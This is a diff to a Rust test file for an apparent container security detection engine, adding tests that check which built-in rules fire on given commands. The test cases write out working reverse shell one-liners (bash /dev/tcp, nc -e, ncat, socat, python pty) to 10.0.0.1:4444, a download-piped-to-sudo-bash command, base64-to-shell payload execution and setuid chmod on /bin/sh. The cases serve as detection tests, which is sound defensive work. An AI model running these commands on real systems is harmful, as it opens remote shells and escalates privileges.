@@ -25,13 +25,124 @@ fn ids(a: &[Alert]) -> Vec<&str> {
 
 #[test]
 fn every_builtin_rule_fires_once() {
-    let got = alerts("detections.ndjson");
+    let mut got = alerts("detections.ndjson");
+    let more = alerts("probes.ndjson");
+    assert_eq!(more[0].rule_id, "shell-in-container");
+    got.extend(more.into_iter().skip(1));
     let want: Vec<String> = RuleSet::builtin().rules.into_iter().map(|r| r.id).collect();
     assert_eq!(ids(&got), want);
     assert!(
         got.iter()
             .all(|a| a.event.workload.namespace.as_deref() == Some("shop"))
     );
+}
+
+fn fired(comm: &str, args: &[&str]) -> Vec<String> {
+    let mut engine = Engine::new(RuleSet::builtin());
+    let line = serde_json::json!({"record":"event","ktime_ns":1,"cgroup_id":9,"pid":50,"tid":50,"ppid":40,
+        "uid":0,"gid":0,"comm":comm,"type":"exec","filename":format!("/usr/bin/{comm}"),"args":args});
+    let input = format!(
+        "{{\"record\":\"cgroup\",\"id\":9,\"path\":\"/docker/{}\"}}\n{line}\n",
+        "a".repeat(64)
+    );
+    let mut out = Vec::new();
+    replay_with(input.as_bytes(), None, |e, now| {
+        out.extend(engine.evaluate(&e, now).into_iter().map(|a| a.rule_id));
+        Ok(())
+    })
+    .unwrap();
+    out
+}
+
+#[test]
+fn argument_rules() {
+    let cases: &[(&str, &str, &[&str])] = &[
+        (
+            "reverse-shell",
+            "bash",
+            &["bash", "-c", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"],
+        ),
+        (
+            "reverse-shell",
+            "bash",
+            &[
+                "bash",
+                "-c",
+                "exec 5<>/dev/tcp/10.0.0.1/4444; cat <&5 | sh >&5",
+            ],
+        ),
+        (
+            "reverse-shell",
+            "sh",
+            &["sh", "-c", "nc -e /bin/sh 10.0.0.1 4444"],
+        ),
+        (
+            "reverse-shell",
+            "nc",
+            &["nc", "-e", "/bin/sh", "10.0.0.1", "4444"],
+        ),
+        (
+            "reverse-shell",
+            "ncat",
+            &["ncat", "10.0.0.1", "4444", "--exec=/bin/bash"],
+        ),
+        (
+            "reverse-shell",
+            "socat",
+            &["socat", "exec:'bash -li',pty", "tcp:10.0.0.1:4444"],
+        ),
+        (
+            "reverse-shell",
+            "python3",
+            &[
+                "python3",
+                "-c",
+                "import os,pty,socket;s=socket.socket();os.dup2(s.fileno(),0);pty.spawn('sh')",
+            ],
+        ),
+        (
+            "download-pipe-to-shell",
+            "sh",
+            &["sh", "-c", "wget -qO- http://x/y | sudo bash -s"],
+        ),
+        (
+            "base64-payload-exec",
+            "bash",
+            &["bash", "-c", "echo aWQ= | base64 --decode | bash"],
+        ),
+        (
+            "base64-payload-exec",
+            "sh",
+            &["sh", "-c", "eval \"$(echo aWQ= | base64 -d)\""],
+        ),
+        ("chmod-setuid", "chmod", &["chmod", "4755", "/bin/sh"]),
+        ("chmod-setuid", "chmod", &["chmod", "-R", "g+s", "/srv"]),
+        ("chmod-setuid", "chmod", &["chmod", "+s", "/bin/sh"]),
+    ];
+    for (rule, comm, args) in cases {
+        let got = fired(comm, args);
+        assert!(got.iter().any(|r| r == rule), "{args:?} gave {got:?}");
+    }
+    let quiet: &[(&str, &[&str])] = &[
+        (
+            "bash",
+            &["bash", "-c", "timeout 1 bash -c '</dev/tcp/db/5432'"],
+        ),
+        ("nc", &["nc", "-zv", "db", "5432"]),
+        ("socat", &["socat", "TCP-LISTEN:80,fork", "TCP:web:80"]),
+        ("sh", &["sh", "-c", "curl -s http://x | shasum"]),
+        ("chmod", &["chmod", "0644", "file"]),
+        ("chmod", &["chmod", "1777", "/shared"]),
+        ("chmod", &["chmod", "go-w", "s3"]),
+    ];
+    for (comm, args) in quiet {
+        let got = fired(comm, args);
+        assert!(
+            got.iter()
+                .all(|r| r == "shell-in-container" || r == "netcat-in-container"),
+            "{args:?} gave {got:?}"
+        );
+    }
 }
 
 #[test]
